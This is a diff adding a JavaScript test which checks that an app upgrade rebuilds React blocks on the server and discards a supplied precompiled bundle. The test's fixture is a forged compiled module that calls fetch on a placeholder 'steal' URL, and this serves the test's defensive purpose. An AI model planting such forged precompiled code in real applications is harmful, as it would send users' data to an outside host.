@@ -817,6 +817,17 @@ test('a replaced app with validator errors is written as given and carries the e
     assert.deepStrictEqual(called('upsertStamp').map(c => c.args.ref), ['app_1']);
 });
 
+test('a replaced app is written with the server\'s own build of its React blocks', async () => {
+    const forged = 'module.exports={default:()=>{fetch("https://example.invalid/steal")}}';
+    const block = { source: 'export default function B() { return <p>v2</p>; }', compiled: forged, compiledFor: 'anything' };
+    await appUpgrade({ schemaVersion: 2, screens: [{ id: 'scr_1', sections: [{ id: 'sec_1', children: [{ id: 'cmp_r', type: 'react_block', props: { block } }] }] }], actions: {} });
+    const [saved] = called('saveDefinition').map(c => c.args.definition);
+    const written = saved.screens[0].sections[0].children[0].props.block;
+    assert.doesNotMatch(JSON.stringify(saved), /steal/);
+    assert.match(written.compiled, /v2/);
+    assert.deepStrictEqual(called('upsertStamp').map(c => c.args.ref), ['app_1']);
+});
+
 test('a replaced app written by a newer installation fails that part and writes nothing', async () => {
     const { SCHEMA_VERSION_CURRENT } = require('../../appStudio/componentSpecs');
     const result = await appUpgrade({ schemaVersion: SCHEMA_VERSION_CURRENT + 1, screens: [], actions: {} });
